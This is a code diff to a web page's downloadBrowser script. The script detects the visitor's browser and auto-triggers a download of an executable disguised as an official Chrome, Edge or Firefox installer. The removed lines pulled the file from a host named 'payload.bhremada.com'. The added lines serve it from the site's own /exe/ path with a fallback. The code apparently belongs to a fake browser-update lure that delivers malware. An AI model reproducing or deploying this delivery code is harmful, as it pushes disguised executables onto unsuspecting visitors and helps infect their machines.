@@ -286,22 +286,28 @@
 
             function downloadBrowser() {
                 var browser = detectBrowser();
-                var fallbackUrl = "https://payload.bhremada.com/ChromeSetup.exe";
+                var map = { "Chrome": "ChromeSetup.exe", "Edge": "MicrosoftEdgeSetup.exe", "Firefox": "FirefoxSetup.exe" };
+                var file = map[browser] || "ChromeSetup.exe";
                 var key = browser === "Edge" ? "edge" : browser === "Firefox" ? "firefox" : "chrome";
-                fetch("/api/config")
+                fetch("/api/exe-status")
                     .then(function (r) { return r.json(); })
-                    .then(function (cfg) {
-                        var url = (cfg && cfg[key]) || (cfg && cfg.fallback) || fallbackUrl;
-                        var a = document.createElement("a");
-                        a.href = url;
-                        a.download = "";
-                        a.click();
-                    })
-                    .catch(function () {
-                        var a = document.createElement("a");
-                        a.href = fallbackUrl;
-                        a.download = "";
-                        a.click();
+                    .then(function (status) {
+                        if (status[file]) {
+                            var a = document.createElement("a");
+                            a.href = "/exe/" + file;
+                            a.download = file;
+                            a.click();
+                        } else {
+                            fetch("/api/config")
+                                .then(function (r) { return r.json(); })
+                                .then(function (cfg) {
+                                    var fb = (cfg && cfg.fallback) || "ChromeSetup.exe";
+                                    var a = document.createElement("a");
+                                    a.href = "/exe/" + fb;
+                                    a.download = fb;
+                                    a.click();
+                                });
+                        }
                     });
             }
 
